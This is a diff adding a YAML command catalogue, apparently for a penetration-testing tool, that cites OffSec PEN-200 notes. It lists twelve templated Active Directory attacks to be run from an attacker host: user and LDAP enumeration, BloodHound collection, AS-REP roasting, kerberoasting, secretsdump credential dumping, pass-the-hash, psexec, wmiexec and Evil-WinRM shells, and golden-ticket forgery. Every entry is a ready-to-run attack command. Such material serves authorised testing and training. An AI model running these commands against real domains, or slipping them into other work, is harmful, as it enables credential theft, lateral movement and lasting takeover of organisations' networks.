@@ -1,0 +1,119 @@
+- id: ad-enum-nxc-users
+  category: active-directory
+  title: Enumerate domain users with NetExec
+  description: List domain users over SMB using a valid credential.
+  roles: [dc]
+  inputs: { user: "", pass: "" }
+  run_on: attacker
+  command: netexec smb {{dc.ip}} -u {{user}} -p {{pass}} --users
+  source: OffSec Pen-200/22. Active Directory Introduction and Enumeration.md
+
+- id: ad-enum-ldapsearch
+  category: active-directory
+  title: LDAP anonymous enumeration
+  description: Dump the naming context over LDAP where credentials are allowed.
+  roles: [dc]
+  inputs: { base: "DC=corp,DC=com" }
+  run_on: attacker
+  command: ldapsearch -x -H ldap://{{dc.ip}} -b "{{base}}"
+  source: OffSec Pen-200/22. Active Directory Introduction and Enumeration.md
+
+- id: ad-bloodhound-collect
+  category: active-directory
+  title: BloodHound collection
+  description: Collect graph data with the python ingestor through a credential.
+  roles: [dc]
+  inputs: { user: "", pass: "", domain: "corp.com" }
+  run_on: attacker
+  command: bloodhound-python -u {{user}} -p '{{pass}}' -d {{domain}} -ns {{dc.ip}} -c All
+  source: OffSec Pen-200/22. Active Directory Introduction and Enumeration.md
+
+- id: ad-kerbrute-userenum
+  category: active-directory
+  title: Kerbrute user enumeration
+  description: Validate usernames against Kerberos pre-auth without locking accounts.
+  roles: [dc]
+  inputs: { domain: "corp.com", list: "users.txt" }
+  run_on: attacker
+  command: kerbrute userenum -d {{domain}} --dc {{dc.ip}} {{list}}
+  source: OffSec Pen-200/23. Attacking Active Directory Authentication.md
+
+- id: ad-asreproast
+  category: active-directory
+  title: AS-REP roasting
+  description: Request AS-REP hashes for accounts without Kerberos pre-auth.
+  roles: [dc]
+  inputs: { domain: "corp.com", user: "", pass: "", list: "users.txt" }
+  run_on: attacker
+  command: impacket-GetNPUsers {{domain}}/ -dc-ip {{dc.ip}} -usersfile {{list}} -format hashcat -outputfile asrep.hash
+  source: OffSec Pen-200/23. Attacking Active Directory Authentication.md
+
+- id: ad-kerberoast
+  category: active-directory
+  title: Kerberoasting
+  description: Request service tickets for SPN accounts and crack them offline.
+  roles: [dc]
+  inputs: { domain: "corp.com", user: "", pass: "" }
+  run_on: attacker
+  command: impacket-GetUserSPNs {{domain}}/{{user}}:'{{pass}}' -dc-ip {{dc.ip}} -request -outputfile kerb.hash
+  source: OffSec Pen-200/23. Attacking Active Directory Authentication.md
+
+- id: ad-secretsdump
+  category: active-directory
+  title: Secretsdump over the network
+  description: Dump SAM and LSA secrets or NTDS from a host with admin credentials.
+  roles: [target]
+  inputs: { domain: "corp.com", user: "", pass: "" }
+  run_on: attacker
+  command: impacket-secretsdump {{domain}}/{{user}}:'{{pass}}'@{{target.ip}}
+  source: OffSec Pen-200/24. Lateral Movement in Active Directory.md
+
+- id: ad-pth-nxc
+  category: active-directory
+  title: Pass the hash with NetExec
+  description: Authenticate over SMB with an NT hash instead of a password.
+  roles: [target]
+  inputs: { user: "", hash: "" }
+  run_on: attacker
+  command: netexec smb {{target.ip}} -u {{user}} -H {{hash}} --local-auth
+  source: OffSec Pen-200/24. Lateral Movement in Active Directory.md
+
+- id: ad-psexec
+  category: active-directory
+  title: Impacket psexec shell
+  description: Get a SYSTEM shell on a host with admin credentials.
+  roles: [target]
+  inputs: { domain: "corp.com", user: "", pass: "" }
+  run_on: attacker
+  command: impacket-psexec {{domain}}/{{user}}:'{{pass}}'@{{target.ip}}
+  source: OffSec Pen-200/24. Lateral Movement in Active Directory.md
+
+- id: ad-wmiexec
+  category: active-directory
+  title: Impacket wmiexec shell
+  description: Semi interactive shell over WMI, quieter than psexec.
+  roles: [target]
+  inputs: { domain: "corp.com", user: "", pass: "" }
+  run_on: attacker
+  command: impacket-wmiexec {{domain}}/{{user}}:'{{pass}}'@{{target.ip}}
+  source: OffSec Pen-200/24. Lateral Movement in Active Directory.md
+
+- id: ad-evil-winrm
+  category: active-directory
+  title: Evil-WinRM session
+  description: Interactive PowerShell over WinRM with a password or hash.
+  roles: [target]
+  inputs: { user: "", pass: "" }
+  run_on: attacker
+  command: evil-winrm -i {{target.ip}} -u {{user}} -p '{{pass}}'
+  source: OffSec Pen-200/24. Lateral Movement in Active Directory.md
+
+- id: ad-golden-ticket
+  category: active-directory
+  title: Golden ticket with ticketer
+  description: Forge a TGT from the krbtgt hash for domain persistence .
+  roles: [dc]
+  inputs: { domain: "corp.com", sid: "", krbtgt_hash: "", user: "Administrator" }
+  run_on: attacker
+  command: impacket-ticketer -nthash {{krbtgt_hash}} -domain-sid {{sid}} -domain {{domain}} {{user}}
+  source: OffSec Pen-200/24. Lateral Movement in Active Directory.md
